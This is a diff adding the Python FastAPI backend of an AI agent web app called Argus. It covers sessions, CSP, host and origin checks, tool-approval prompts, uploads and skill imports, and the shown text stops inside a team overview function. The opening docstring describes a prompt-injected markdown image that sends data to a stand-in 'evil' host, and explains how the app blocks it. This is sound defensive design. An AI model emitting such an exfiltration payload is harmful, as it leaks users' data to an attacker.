@@ -1,0 +1,1408 @@
+"""Argus web app backend.  `argus-web` -> http://127.0.0.1:7860
+
+Security model for the browser surface:
+  * Login: one-time magic link printed in your terminal, or the generated password. Sessions are random
+    256-bit tokens in an HttpOnly + SameSite=Strict cookie; only their SHA-256 is stored (encrypted).
+  * Every request: Host allow-list (stops DNS rebinding). Every API mutation: same-origin Origin header and a
+    custom X-Argus header (a cross-site page can send neither without a CORS preflight, which we never allow).
+  * Strict Content-Security-Policy: scripts/styles/images only from this server. Markdown images pointing
+    anywhere else are stripped client-side and blocked by CSP, so a prompt-injected "![](https://evil/?data=...)"
+    cannot exfiltrate anything.
+  * Approvals: risky tools pause and show you an approval card; no answer within 5 minutes = denied.
+  * Uploads land in the sandbox workspace; only files from there can be attached.
+"""
+
+from __future__ import annotations
+
+import asyncio
+import hashlib
+import json
+import os
+import queue
+import re
+import secrets
+import subprocess
+import threading
+import time
+import uuid
+from collections import deque
+from datetime import datetime
+from pathlib import Path
+
+import uvicorn
+from fastapi import FastAPI, File, Request, UploadFile
+from fastapi.responses import FileResponse, HTMLResponse, JSONResponse, RedirectResponse, StreamingResponse
+
+from .. import agentskills, auth, business, connectors, documents, limits, models, reports, sandbox, security, skills, social, team
+from ..agent import Agent
+from ..config import load_config
+from ..personal import PROFILE_FIELDS
+from ..personas import list_personas
+
+STATIC = Path(__file__).parent / "static"
+CFG = load_config()
+skills.configure(CFG)
+auth.setup_env(CFG)
+
+app = FastAPI(title="Argus", docs_url=None, redoc_url=None, openapi_url=None)
+STATE = {"hosts": {"127.0.0.1:7860", "localhost:7860"}, "origins": {"http://127.0.0.1:7860", "http://localhost:7860"},
+         "base": "http://127.0.0.1:7860", "secure": False}
+COOKIE = "argus_session"
+SESSION_TTL = 30 * 86400
+MAGIC: dict[str, float] = {}
+LOGIN_FAILS: deque = deque()
+UPLOADS = Path(CFG["data_dir"]) / "workspace" / ".uploads"
+UPLOADS.mkdir(parents=True, exist_ok=True)
+IMAGES = Path(CFG["data_dir"]) / "images"
+
+CSP = ("default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self' data: blob:; font-src 'self'; "
+       "connect-src 'self'; object-src 'none'; base-uri 'none'; form-action 'self'; frame-ancestors 'none'")
+SEC_HEADERS = {"Content-Security-Policy": CSP, "X-Content-Type-Options": "nosniff", "X-Frame-Options": "DENY",
+               "Referrer-Policy": "no-referrer", "Cross-Origin-Opener-Policy": "same-origin",
+               "Cross-Origin-Resource-Policy": "same-origin",
+               "Permissions-Policy": "camera=(), microphone=(), geolocation=(), payment=(), usb=()"}
+
+
+def st():
+    return skills.store()
+
+
+# --------------------------------------------------------------------------- sessions
+
+def _h(token: str) -> str:
+    return hashlib.sha256(token.encode()).hexdigest()
+
+
+def new_session() -> str:
+    token = secrets.token_urlsafe(32)
+    sessions = {k: v for k, v in (st().get("web_sessions", {}) or {}).items() if v > time.time()}
+    sessions[_h(token)] = time.time() + SESSION_TTL
+    st().put("web_sessions", sessions)
+    return token
+
+
+def valid_session(token: str | None) -> bool:
+    if not token:
+        return False
+    exp = (st().get("web_sessions", {}) or {}).get(_h(token))
+    return bool(exp and exp > time.time())
+
+
+def end_session(token: str | None) -> None:
+    sessions = st().get("web_sessions", {}) or {}
+    sessions.pop(_h(token or ""), None)
+    st().put("web_sessions", sessions)
+
+
+def magic_link(port: int) -> str:
+    token = secrets.token_urlsafe(24)
+    MAGIC[_h(token)] = time.time() + 600
+    return f"{STATE['base']}/auth/magic?t={token}"
+
+
+def _set_cookie(resp, token: str):
+    resp.set_cookie(COOKIE, token, max_age=SESSION_TTL, httponly=True, samesite="strict", path="/", secure=STATE["secure"])
+    return resp
+
+
+# --------------------------------------------------------------------------- middleware
+
+# The OAuth callback is reached from the provider's site, so the SameSite=Strict session cookie isn't sent with it.
+# It is safe without one: it only accepts a single-use state that a signed-in session created minutes earlier.
+PUBLIC = {"/login", "/api/login", "/api/login/info", "/auth/magic", "/favicon.svg", "/api/oauth/reddit/callback"}
+
+
+@app.middleware("http")
+async def guard(request: Request, call_next):
+    if request.headers.get("host", "") not in STATE["hosts"]:
+        return JSONResponse({"error": "host not allowed"}, status_code=421)
+    path = request.url.path
+    if request.method not in ("GET", "HEAD"):
+        if request.headers.get("origin") not in STATE["origins"] or request.headers.get("x-argus") != "1":
+            return JSONResponse({"error": "cross-site request blocked"}, status_code=403)
+    public = path in PUBLIC or path.startswith("/static/login") or path.startswith("/static/vendor/") or path == "/static/app.css"
+    if not public and not valid_session(request.cookies.get(COOKIE)):
+        if path.startswith("/api/"):
+            return JSONResponse({"error": "not signed in"}, status_code=401)
+        return RedirectResponse("/login", status_code=303)
+    resp = await call_next(request)
+    for k, v in SEC_HEADERS.items():
+        resp.headers.setdefault(k, v)
+    if STATE["secure"]:
+        resp.headers.setdefault("Strict-Transport-Security", "max-age=31536000")
+    if path.startswith("/api/"):
+        resp.headers["Cache-Control"] = "no-store"
+    elif path.startswith("/static/") or path in ("/", "/favicon.svg"):
+        resp.headers["Cache-Control"] = "no-cache"  # always revalidate, so updates show up immediately
+    return resp
+
+
+# --------------------------------------------------------------------------- pages & login
+
+@app.get("/")
+def index():
+    return FileResponse(STATIC / "index.html")
+
+
+@app.get("/login")
+def login_page():
+    return FileResponse(STATIC / "login.html")
+
+
+@app.get("/favicon.svg")
+def favicon():
+    return FileResponse(STATIC / "favicon.svg", media_type="image/svg+xml")
+
+
+@app.get("/static/{name:path}")
+def static(name: str):
+    p = (STATIC / name).resolve()
+    if STATIC.resolve() not in p.parents or not p.is_file():
+        return JSONResponse({"error": "not found"}, status_code=404)
+    return FileResponse(p)
+
+
+@app.post("/api/login")
+async def login(request: Request):
+    now = time.monotonic()
+    while LOGIN_FAILS and now - LOGIN_FAILS[0] > 300:
+        LOGIN_FAILS.popleft()
+    if len(LOGIN_FAILS) >= 10:
+        return JSONResponse({"error": "Too many attempts. Wait a few minutes."}, status_code=429)
+    body = await request.json()
+    if not secrets.compare_digest(str(body.get("password", "")).encode(), st().secret("web_password").encode()):
+        LOGIN_FAILS.append(now)
+        await asyncio.sleep(0.6)
+        return JSONResponse({"error": "Wrong password."}, status_code=401)
+    return _set_cookie(JSONResponse({"ok": True}), new_session())
+
+
+@app.get("/auth/magic")
+def magic(t: str = ""):
+    exp = MAGIC.pop(_h(t), None)
+    if not exp or exp < time.time():
+        return RedirectResponse("/login?expired=1", status_code=303)
+    return _set_cookie(RedirectResponse("/", status_code=303), new_session())
+
+
+@app.post("/api/logout")
+def logout(request: Request):
+    end_session(request.cookies.get(COOKIE))
+    resp = JSONResponse({"ok": True})
+    resp.delete_cookie(COOKIE, path="/")
+    return resp
+
+
+MIN_PASSWORD = 12
+
+
+def password_chosen() -> bool:
+    """False until you pick your own password; before that Argus uses a random one it generated."""
+    return bool((st().get("web_meta", {}) or {}).get("password_chosen"))
+
+
+def save_password(new: str) -> str | None:
+    """Store your password. Returns an error message, or None when it was saved."""
+    if len(new) < MIN_PASSWORD:
+        return f"Use at least {MIN_PASSWORD} characters. A few random words work well."
+    s = st().get("secrets", {})
+    s["web_password"] = new
+    st().put("secrets", s)
+    meta = st().get("web_meta", {}) or {}
+    meta["password_chosen"] = True
+    st().put("web_meta", meta)
+    return None
+
+
+@app.get("/api/login/info")
+def login_info():
+    """For the sign-in page: is this the first visit (no password of your own yet)? Reveals nothing else."""
+    return {"first_run": not password_chosen()}
+
+
+@app.post("/api/password")
+async def change_password(request: Request):
+    body = await request.json()
+    if not secrets.compare_digest(str(body.get("current", "")).encode(), st().secret("web_password").encode()):
+        return JSONResponse({"error": "Current password is wrong."}, status_code=401)
+    err = save_password(str(body.get("new", "")))
+    if err:
+        return JSONResponse({"error": err}, status_code=400)
+    st().put("web_sessions", {})
+    return {"ok": True}
+
+
+@app.post("/api/password/setup")
+async def setup_password(request: Request):
+    """First run: you're signed in (with the terminal link) and choose your own password. Only works once;
+    after that, changing it needs the current password."""
+    if password_chosen():
+        return JSONResponse({"error": "You already chose a password. Change it under Security."}, status_code=409)
+    err = save_password(str((await request.json()).get("new", "")))
+    if err:
+        return JSONResponse({"error": err}, status_code=400)
+    st().put("web_sessions", {})  # sign out every other browser, keep this one signed in
+    return _set_cookie(JSONResponse({"ok": True}), new_session())
+
+
+# --------------------------------------------------------------------------- state / brains
+
+def _brain(groups: list[dict] | None = None) -> str | None:
+    """Your chosen brain if it's still connected, otherwise the first featured model."""
+    groups = models.picker() if groups is None else groups
+    saved = (st().get("prefs", {}) or {}).get("brain")
+    if saved == "claude-code" and any(g["id"] == "claude" for g in groups):
+        saved = "claude-code/opus"  # older choice "your plan's default": shown as Claude's default model
+    if saved and models.is_allowed(saved, groups):
+        return saved
+    return next((g["models"][0]["value"] for g in groups if g["models"]), None)
+
+
+# The sidebar menu is yours: show, hide and reorder the built-in pages, and add your own entries, such as a chat
+# with Argus for one purpose (its own persona and opening instructions), a teammate, or one project's board.
+BUILTIN_MENU = ("chat", "team", "board", "approvals", "leads")
+DEFAULT_MENU = [{"id": v, "kind": "view", "show": v != "leads"} for v in BUILTIN_MENU]
+MENU_KINDS = {"view", "chat", "mate", "board"}
+
+
+def _clean_menu(items) -> list[dict] | None:
+    import re
+
+    if not isinstance(items, list) or len(items) > 30:
+        return None
+    out, seen = [], set()
+    word = lambda v, n: str(v or "").strip()[:n]
+    for it in items:
+        if not isinstance(it, dict) or it.get("kind") not in MENU_KINDS:
+            return None
+        kind = it["kind"]
+        iid = word(it.get("id"), 40)
+        if kind == "view":
+            if iid not in BUILTIN_MENU:
+                return None
+        elif not re.fullmatch(r"c_[a-z0-9]{4,16}", iid):
+            return None
+        if iid in seen:
+            return None
+        seen.add(iid)
+        e = {"id": iid, "kind": kind, "show": bool(it.get("show", True))}
+        if kind != "view":
+            e["label"] = word(it.get("label"), 40) or "Untitled"
+            e["icon"] = word(it.get("icon"), 20) if re.fullmatch(r"[a-z-]{1,20}", str(it.get("icon") or "")) else "message"
+        if kind == "chat":
+            e["persona"] = word(it.get("persona"), 40)
+            e["prompt"] = word(it.get("prompt"), 2000)
+        elif kind == "mate":
+            e["agent"] = word(it.get("agent"), 40)
+        elif kind == "board":
+            e["project"] = word(it.get("project"), 40)
+        out.append(e)
+    for v in BUILTIN_MENU:  # built-ins can be hidden, never lost
+        if v not in seen:
+            out.append({"id": v, "kind": "view", "show": False})
+    return out
+
+
+def _menu() -> list[dict]:
+    return _clean_menu((st().get("prefs", {}) or {}).get("menu")) or [dict(m) for m in DEFAULT_MENU]
+
+
+@app.post("/api/menu")
+async def save_menu(request: Request):
+    body = await request.json()
+    items = DEFAULT_MENU if body.get("reset") else _clean_menu(body.get("items"))
+    if items is None:
+        return JSONResponse({"error": "That menu doesn't look right."}, status_code=400)
+    p = st().get("prefs", {}) or {}
+    p["menu"] = items
+    st().put("prefs", p)
+    return {"ok": True, "menu": _menu()}
+
+
+@app.get("/api/state")
+def state():
+    groups = models.picker()
+    prof = skills.personal().profile()
+    return {
+        "providers": groups,
+        "brains": [{"value": v, "label": l} for v, l in models.flat(groups)],
+        "brain": _brain(groups),
+        "brain_chosen": bool((st().get("prefs", {}) or {}).get("brain")),
+        "personas": list_personas(CFG.get("personas")),
+        "persona": (st().get("prefs", {}) or {}).get("persona", CFG["persona"]),
+        "profile": prof,
+        "profile_fields": PROFILE_FIELDS,
+        "sandbox": sandbox.pick_backend(CFG),
+        "claude_installed": bool(auth.shutil.which("claude")),
+        "api_providers": list(auth.API_KEY_ENV),
+        "saved_keys": auth.saved_api_keys(),
+        "kb_count": len(skills.personal().kb_sources()),
+        "memory_count": len(skills.personal().memories()),
+        "outbox_pending": sum(1 for i in business.outbox() if i["status"] == "pending"),
+        "password_chosen": password_chosen(),
+        "effort": (st().get("prefs", {}) or {}).get("effort", ""),
+        "efforts": list(auth.EFFORTS),
+        "menu": _menu(),
+    }
+
+
+@app.get("/api/models/{provider_id}")
+def provider_models(provider_id: str):
+    """Every model of one connected provider, for "More models" in the brain menu."""
+    return {"models": models.all_models(provider_id[:40])}
+
+
+@app.post("/api/prefs")
+async def prefs(request: Request):
+    body = await request.json()
+    p = st().get("prefs", {}) or {}
+    for k in ("brain", "persona", "theme"):
+        if k in body and isinstance(body[k], str) and len(body[k]) < 200:
+            p[k] = body[k]
+    if "effort" in body and body["effort"] in ("", *auth.EFFORTS):
+        p["effort"] = body["effort"]
+    st().put("prefs", p)
+    return {"ok": True}
+
+
+FLOWS: dict[str, auth.LoginFlow] = {}
+
+
+@app.post("/api/auth/claude/start")
+async def claude_start():
+    cs = await asyncio.to_thread(auth.claude_status, True)
+    if not cs["installed"]:
+        return {"error": "Claude Code isn't installed on this computer."}
+    if cs["loggedIn"]:
+        await prefs_set("brain", "claude-code")  # already signed in: connecting means "use Claude"
+        return {"signed_in": True}
+    if "claude" in FLOWS:
+        FLOWS.pop("claude").cancel()
+    flow = FLOWS["claude"] = auth.claude_login()
+    url = await asyncio.to_thread(flow.wait_for_link)
+    return {"url": url} if url else {"error": "Couldn't start sign-in. Run `claude auth login` in a terminal."}
+
+
+@app.post("/api/auth/claude/code")
+async def claude_code(request: Request):
+    code = str((await request.json()).get("code", "")).strip()
+    flow = FLOWS.get("claude")
+    if not flow or flow.done():
+        return {"error": "Start the Claude sign-in first."}
+    if not re.fullmatch(r"[A-Za-z0-9_\-#.~]{8,512}", code):
+        return {"error": "That doesn't look like a Claude sign-in code."}
+    flow.send(code)
+    await asyncio.to_thread(flow.wait, 30)
+    if (await asyncio.to_thread(auth.claude_status, True))["loggedIn"]:
+        FLOWS.pop("claude", None)
+        await prefs_set("brain", "claude-code")
+        return {"signed_in": True}
+    return {"error": "Sign-in didn't complete. Check the code and try again.", "log": "\n".join(flow.lines[-3:])}
+
+
+@app.post("/api/auth/chatgpt/start")
+async def chatgpt_start():
+    if auth.chatgpt_status():
+        await prefs_set("brain", "chatgpt/gpt-5.4")
+        return {"signed_in": True}
+    if "chatgpt" in FLOWS:
+        FLOWS.pop("chatgpt").cancel()
+    flow = FLOWS["chatgpt"] = auth.chatgpt_login()
+    url = await asyncio.to_thread(flow.wait_for_link, 20)
+    return {"url": url, "code": flow.code()} if url else {"error": "Couldn't start ChatGPT sign-in."}
+
+
+@app.get("/api/auth/chatgpt/check")
+async def chatgpt_check():
+    if auth.chatgpt_status():
+        await prefs_set("brain", "chatgpt/gpt-5.4")
+        return {"signed_in": True}
+    return {"signed_in": False}
+
+
+@app.post("/api/auth/apikey")
+async def apikey(request: Request):
+    body = await request.json()
+    env = auth.API_KEY_ENV.get(body.get("provider", ""))
+    if not env:
+        return {"error": "Unknown provider."}
+    key = str(body.get("key", "")).strip()
+    auth.save_api_key(env, key)
+    if key:
+        model = auth.default_model_for_env(env)
+        if model:
+            await prefs_set("brain", model)
+    return {"ok": True}
+
+
+async def prefs_set(k, v):
+    p = st().get("prefs", {}) or {}
+    p[k] = v
+    st().put("prefs", p)
+
+
+# --------------------------------------------------------------------------- conversations
+
+def _index() -> list[dict]:
+    return st().get("conversations", []) or []
+
+
+def _save_conv(conv: dict) -> None:
+    conv["updated"] = datetime.now().isoformat(timespec="seconds")
+    st().put(f"conv-{conv['id']}", conv)
+    idx = [c for c in _index() if c["id"] != conv["id"]]
+    idx.insert(0, {"id": conv["id"], "title": conv["title"], "updated": conv["updated"], "purpose": conv.get("purpose")})
+    st().put("conversations", idx[:500])
+
+
+def _load_conv(cid: str) -> dict | None:
+    if not re.fullmatch(r"[a-f0-9]{16}", cid or ""):
+        return None
+    return st().get(f"conv-{cid}")
+
+
+@app.get("/api/conversations")
+def conversations():
+    return _index()
+
+
+@app.get("/api/conversations/{cid}")
+def conversation(cid: str):
+    c = _load_conv(cid)
+    if not c:
+        return JSONResponse({"error": "not found"}, status_code=404)
+    return {"id": c["id"], "title": c["title"], "display": c.get("display", []), "model": c.get("model"), "purpose": c.get("purpose")}
+
+
+@app.patch("/api/conversations/{cid}")
+async def rename(cid: str, request: Request):
+    c = _load_conv(cid)
+    if not c:
+        return JSONResponse({"error": "not found"}, status_code=404)
+    c["title"] = str((await request.json()).get("title", ""))[:120] or c["title"]
+    _save_conv(c)
+    return {"ok": True}
+
+
+@app.delete("/api/conversations/{cid}")
+def delete_conv(cid: str):
+    if not re.fullmatch(r"[a-f0-9]{16}", cid):
+        return JSONResponse({"error": "bad id"}, status_code=400)
+    (Path(CFG["data_dir"]) / f"conv-{cid}.enc").unlink(missing_ok=True)
+    st().put("conversations", [c for c in _index() if c["id"] != cid])
+    return {"ok": True}
+
+
+# --------------------------------------------------------------------------- chat (streaming + live approvals)
+
+PENDING: dict[str, dict] = {}
+RUNS: dict[str, dict] = {}
+URL_RE = re.compile(r"https?://[^\s<>\"')\]]+")
+
+
+def _strip(result: str) -> str:
+    r = re.sub(r"^<untrusted_content[^>]*>\n?", "", result.strip())
+    return re.sub(r"\n?</untrusted_content>\n?" + re.escape(security.UNTRUSTED_NOTICE) + r"\s*$", "", r)
+
+
+def _sources(result: str) -> list[str]:
+    seen = []
+    for u in URL_RE.findall(result):
+        u = u.rstrip(".,;")
+        if u not in seen and "duckduckgo.com/y.js" not in u:
+            seen.append(u)
+    return seen[:12]
+
+
+@app.post("/api/chat")
+async def chat(request: Request):
+    body = await request.json()
+    text = str(body.get("message", "")).strip()
+    if not text:
+        return JSONResponse({"error": "empty message"}, status_code=400)
+    model = str(body.get("model") or "") or _brain()
+    if not model:
+        return JSONResponse({"error": "Sign in to a brain first."}, status_code=400)
+    if not models.is_allowed(model):
+        return JSONResponse({"error": "That brain isn't connected. Pick one from the brain menu."}, status_code=400)
+    attachments = []
+    for a in body.get("attachments", [])[:10]:
+        p = Path(str(a)).resolve()
+        if UPLOADS.resolve() in p.parents and p.is_file():
+            attachments.append(str(p))
+    cid = body.get("conversation_id")
+    conv = _load_conv(cid) if cid else None
+    if not conv:
+        conv = {"id": uuid.uuid4().hex[:16], "title": text[:60] + ("…" if len(text) > 60 else ""),
+                "created": datetime.now().isoformat(timespec="seconds"), "messages": [], "display": [],
+                "tainted": False, "claude_session": None}
+        item = next((m for m in _menu() if m["kind"] == "chat" and m["id"] == str(body.get("purpose") or "")), None)
+        if item:
+            conv["purpose"] = item["id"]
+    persona = str(body.get("persona") or CFG["persona"])
+    if body.get("deep"):
+        text = f"Use deep_search to research this thoroughly, then give a well-structured, cited answer:\n\n{text}"
+    q: queue.Queue = queue.Queue()
+    run = RUNS[conv["id"]] = {"stop": False}
+
+    def approver(tool: str, args: str, reason: str) -> bool:
+        rid = uuid.uuid4().hex
+        ev = threading.Event()
+        PENDING[rid] = {"event": ev, "allow": False, "conv": conv["id"]}
+        q.put({"type": "approval", "id": rid, "tool": tool, "args": security.redact(args)[:4000], "reason": reason})
+        ev.wait(300)
+        item = PENDING.pop(rid, {})
+        q.put({"type": "approval_done", "id": rid, "allow": bool(item.get("allow"))})
+        return bool(item.get("allow"))
+
+    def worker():
+        effort = (st().get("prefs", {}) or {}).get("effort", "")
+        purpose = next((m.get("prompt", "") for m in _menu() if m["kind"] == "chat" and m["id"] == conv.get("purpose")), "")
+        cfg = {**CFG, "model": model, "persona": persona, "think": bool(body.get("think")), "effort": effort, "purpose": purpose}
+        cfg.update(team.authority_cfg(business.authority(), cfg))  # the owner's "how much may Argus do alone" setting
+        agent = Agent(cfg, approver=approver)
+        agent.messages = conv.get("messages", [])
+        agent.tainted = bool(conv.get("tainted"))
+        agent.claude_session = conv.get("claude_session")
+        user_turn = {"role": "user", "content": str(body.get("message", "")), "files": [Path(a).name.split("-", 1)[-1] for a in attachments],
+                     "deep": bool(body.get("deep"))}
+        turn = {"role": "assistant", "content": "", "steps": [], "images": [], "model": model}
+        q.put({"type": "conversation", "id": conv["id"], "title": conv["title"]})
+        try:
+            for ev in agent.chat(text, attachments):
+                if run["stop"]:
+                    q.put({"type": "error", "text": "Stopped."})
+                    break
+                t = ev["type"]
+                if t == "text":
+                    turn["content"] += ev["text"]
+                    q.put(ev)
+                elif t == "reasoning":
+                    q.put(ev)
+                elif t == "tool_call":
+                    step = {"name": ev["name"], "args": security.redact(ev["args"])[:600], "status": "running"}
+                    turn["steps"].append(step)
+                    q.put({"type": "tool_call", "name": step["name"], "args": step["args"]})
+                elif t == "tool_result":
+                    res = ev["result"]
+                    step = next((s for s in turn["steps"] if s["status"] == "running"), None)
+                    imgs = [f"/api/images/{Path(m).name}" for m in re.findall(r"Image saved: (\S+\.png)", res)]
+                    turn["images"] += imgs
+                    info = {"preview": _strip(res)[:1500], "sources": _sources(res), "images": imgs}
+                    if step:
+                        step.update(status="done", **info)
+                    q.put({"type": "tool_result", "name": ev["name"] or (step or {}).get("name", ""), **info})
+                elif t == "blocked":
+                    step = next((s for s in turn["steps"] if s["status"] == "running"), None)
+                    if step:
+                        step.update(status="blocked", reason=ev["reason"])
+                    q.put(ev)
+                elif t == "error":
+                    turn["error"] = ev["text"]
+                    if limits.is_limit(ev["text"]):
+                        rest = limits.hit(model, ev["text"])
+                        turn["error"] = f"{brain_name(model)}: {limits.friendly(rest)}. Your team's work is saved and continues then."
+                    q.put({**ev, "text": turn["error"]})
+            if not turn.get("error") and limits.is_notice(turn["content"]):
+                rest = limits.hit(model, turn["content"])
+                turn["error"] = f"{brain_name(model)}: {limits.friendly(rest)}. Your team's work is saved and continues then."
+                q.put({"type": "error", "text": turn["error"]})
+        except Exception as e:
+            turn["error"] = f"{type(e).__name__}: {security.redact(str(e))}"
+            q.put({"type": "error", "text": turn["error"]})
+        finally:
+            conv["messages"] = agent.messages
+            conv["tainted"] = agent.tainted
+            conv["claude_session"] = agent.claude_session
+            conv["model"] = model
+            conv["display"] = conv.get("display", []) + [user_turn, turn]
+            _save_conv(conv)
+            RUNS.pop(conv["id"], None)
+            q.put({"type": "done", "id": conv["id"]})
+
+    threading.Thread(target=worker, daemon=True).start()
+
+    async def stream():
+        while True:
+            ev = await asyncio.to_thread(q.get)
+            yield json.dumps(ev) + "\n"
+            if ev["type"] == "done":
+                break
+
+    return StreamingResponse(stream(), media_type="application/x-ndjson")
+
+
+def brain_name(model: str) -> str:
+    return {"claude-code": "Claude", "chatgpt": "ChatGPT"}.get(model.split("/", 1)[0], model)
+
+
+@app.post("/api/approve")
+async def approve(request: Request):
+    body = await request.json()
+    item = PENDING.get(str(body.get("id", "")))
+    if not item:
+        return {"error": "That request already expired."}
+    item["allow"] = bool(body.get("allow"))
+    item["event"].set()
+    return {"ok": True}
+
+
+@app.post("/api/stop")
+async def stop(request: Request):
+    cid = str((await request.json()).get("conversation_id", ""))
+    if cid in RUNS:
+        RUNS[cid]["stop"] = True
+    for item in PENDING.values():
+        if item["conv"] == cid:
+            item["event"].set()
+    return {"ok": True}
+
+
+# --------------------------------------------------------------------------- uploads & images
+
+SAFE_NAME = re.compile(r"[^A-Za-z0-9._ -]")
+
+
+@app.post("/api/upload")
+async def upload(file: UploadFile = File(...)):
+    name = SAFE_NAME.sub("_", Path(file.filename or "file").name)[:120] or "file"
+    data = await file.read(50_000_001)
+    if len(data) > 50_000_000:
+        return JSONResponse({"error": "File too large (50 MB max)."}, status_code=413)
+    try:
+        security._deny_check(str(UPLOADS / name), name)
+    except security.SecurityError as e:
+        return JSONResponse({"error": str(e)}, status_code=400)
+    dest = UPLOADS / f"{uuid.uuid4().hex[:8]}-{name}"
+    dest.write_bytes(data)
+    os.chmod(dest, 0o600)
+    return {"path": str(dest), "name": name, "size": len(data)}
+
+
+@app.get("/api/files/{name}")
+def output_file(name: str):
+    """Documents agents made for you (make_pdf), from your output folder only."""
+    p = documents.file_path(name)
+    if not p:
+        return JSONResponse({"error": "not found"}, status_code=404)
+    resp = FileResponse(p, filename=p.name, content_disposition_type="inline" if p.suffix in (".pdf", ".png", ".jpg", ".jpeg", ".gif", ".webp") else "attachment")
+    if p.suffix.lower() in (".html", ".htm", ".svg", ".xml"):  # agent-made pages must never run as this app
+        resp.headers["Content-Security-Policy"] = "sandbox; default-src 'none'"
+    return resp
+
+
+@app.get("/api/images/{name}")
+def image(name: str):
+    p = (IMAGES / name).resolve()
+    if IMAGES.resolve() not in p.parents or not p.is_file() or p.suffix.lower() not in (".png", ".jpg", ".jpeg", ".webp"):
+        return JSONResponse({"error": "not found"}, status_code=404)
+    return FileResponse(p)
+
+
+# --------------------------------------------------------------------------- personal: profile, memory, notes, feedback
+
+@app.get("/api/profile")
+def get_profile():
+    return skills.personal().profile()
+
+
+@app.post("/api/profile")
+async def set_profile(request: Request):
+    body = await request.json()
+    for k, v in body.items():
+        if re.fullmatch(r"[a-z_]{1,40}", str(k)) and isinstance(v, str) and not security.find_secret(v):
+            skills.personal().set_profile(k, v[:1000])
+    return skills.personal().profile()
+
+
+@app.get("/api/memories")
+def memories():
+    return list(reversed(skills.personal().memories()))
+
+
+@app.post("/api/memories")
+async def add_memory(request: Request):
+    fact = str((await request.json()).get("fact", "")).strip()[:500]
+    if not fact or security.find_secret(fact):
+        return JSONResponse({"error": "Empty or looks like a secret."}, status_code=400)
+    return {"id": skills.personal().add_memory(fact, source="you")}
+
+
+@app.delete("/api/memories/{mid}")
+def delete_memory(mid: int):
+    return {"ok": skills.personal().delete_memory(mid)}
+
+
+@app.get("/api/notes")
+def notes():
+    return [{"source": s, "name": Path(s).name.split("-", 1)[-1] if str(UPLOADS) in s else Path(s).name, "passages": n}
+            for s, n in skills.personal().kb_sources().items()]
+
+
+@app.post("/api/notes")
+async def learn(file: UploadFile = File(...)):
+    up = await upload(file)
+    if isinstance(up, JSONResponse):
+        return up
+    text = await asyncio.to_thread(skills.read_file, up["path"], 2_000_000)
+    if text.startswith(("read_file failed", "read_file blocked")):
+        return JSONResponse({"error": text}, status_code=400)
+    n = skills.personal().kb_add(up["path"], security.redact(text))
+    return {"name": up["name"], "passages": n}
+
+
+# --------------------------------------------------------------------------- agent skills
+
+def _skill_view(s: dict) -> dict:
+    return {k: s[k] for k in ("name", "description", "source", "license", "enabled")}
+
+
+@app.get("/api/skills")
+def skills_list():
+    return {"skills": [_skill_view(s) for s in agentskills.catalog(include_disabled=True)], "status": agentskills.status()}
+
+
+@app.post("/api/skills/sync")
+async def skills_sync(request: Request):
+    body = await request.json()
+    try:
+        commit = await asyncio.to_thread(agentskills.latest_commit) if body.get("latest") else agentskills.PIN
+        return await asyncio.to_thread(agentskills.sync, commit)
+    except Exception as e:
+        return _bad(e)
+
+
+@app.post("/api/skills/upload")
+async def skills_upload(file: UploadFile = File(...)):
+    import io
+    import zipfile
+
+    data = await file.read(agentskills.MAX_SKILL_BYTES + 1)
+    if len(data) > agentskills.MAX_SKILL_BYTES:
+        return _bad(ValueError("that file is larger than 12 MB"))
+    name = Path(file.filename or "skill").stem
+    try:
+        if (file.filename or "").lower().endswith(".zip"):
+            files, total = {}, 0
+            with zipfile.ZipFile(io.BytesIO(data)) as z:
+                infos = [i for i in z.infolist() if not i.is_dir()]
+                if len(infos) > 500:
+                    raise ValueError("too many files in that zip")
+                roots = {i.filename.split("/")[0] for i in infos}
+                strip = len(roots) == 1 and all("/" in i.filename for i in infos)  # a zip of one folder
+                for i in infos:
+                    if (i.external_attr >> 16) & 0o170000 == 0o120000:
+                        raise ValueError("symlinks aren't allowed in a skill")
+                    total += i.file_size
+                    if total > agentskills.MAX_SKILL_BYTES:
+                        raise ValueError("that skill unpacks to more than 12 MB")
+                    rel = i.filename.split("/", 1)[1] if strip else i.filename
+                    if ".." in Path(rel).parts or rel.startswith("/"):
+                        raise ValueError(f"bad file path in the zip: {rel!r}")
+                    if rel.startswith("__MACOSX") or "/." in "/" + rel:
+                        continue  # Finder clutter and hidden files
+                    files[rel] = z.read(i)
+                if strip:
+                    name = roots.pop()
+        else:
+            files = {"SKILL.md": data}
+        s = agentskills.add_custom(name, files)
+    except (ValueError, zipfile.BadZipFile) as e:
+        return _bad(e)
+    return _skill_view(s)
+
+
+@app.post("/api/skills/{name}")
+async def skills_toggle(name: str, request: Request):
+    body = await request.json()
+    agentskills.set_enabled(name, bool(body.get("enabled")))
+    return {"ok": True}
+
+
+@app.delete("/api/skills/{name}")
+def skills_delete(name: str):
+    return {"ok": agentskills.remove_custom(name)}
+
+
+@app.delete("/api/notes")
+def unlearn(source: str):
+    return {"removed": skills.personal().kb_remove(source)}
+
+
+@app.post("/api/feedback")
+async def feedback(request: Request):
+    body = await request.json()
+    skills.personal().add_feedback(bool(body.get("good")), str(body.get("text", ""))[:2000], str(body.get("note", ""))[:500])
+    return {"ok": True}
+
+
+# --------------------------------------------------------------------------- team
+
+def _bad(e: Exception, code: int = 400):
+    return JSONResponse({"error": security.redact(str(e))[:300]}, status_code=code)
+
+
+@app.get("/api/team")
+def team_overview():
+    s = team.status()
+    pending = [i for i in business.outbox() if i["status"] == "pending"]
+    queued = [t for t in business.tasks() if t["status"] in ("queued", "running")]
+    all_runs = skills.store().get("team_runs", []) or []
+    agents = []
+    for a in team.roster():
+        last = next((r for r in reversed(all_runs) if r["agent"] == a["id"]), None)
+        try:
+            nxt = team.next_run(a["schedule"]) if a["enabled"] else None
+        except ValueError:
+            nxt = None
+        agents.append({**{k: a[k] for k in ("id", "title", "dept", "icon", "schedule", "enabled", "autonomy", "brain",
+                                            "mission", "routine", "tools", "requires", "team", "custom")},
+                       "unmet": team.unmet(a), "next_run": nxt.isoformat(timespec="minutes") if nxt else None,
+                       "pending": sum(1 for i in pending if i["agent"] == a["id"]),
+                       "queued": sum(1 for t in queued if t["agent"] == a["id"] and t["status"] == "queued"),
+                       "working": bool(s["current"] and s["current"].get("agent") == a["id"]) or
+                                  any(t["agent"] == a["id"] and t["status"] == "running" for t in queued),
+                       "last": {k: last.get(k) for k in ("id", "status", "started", "finished", "kind")} |
+                               {"summary": (last.get("report") or last.get("error") or "")[:240]} if last else None})
+    leads = business.leads()
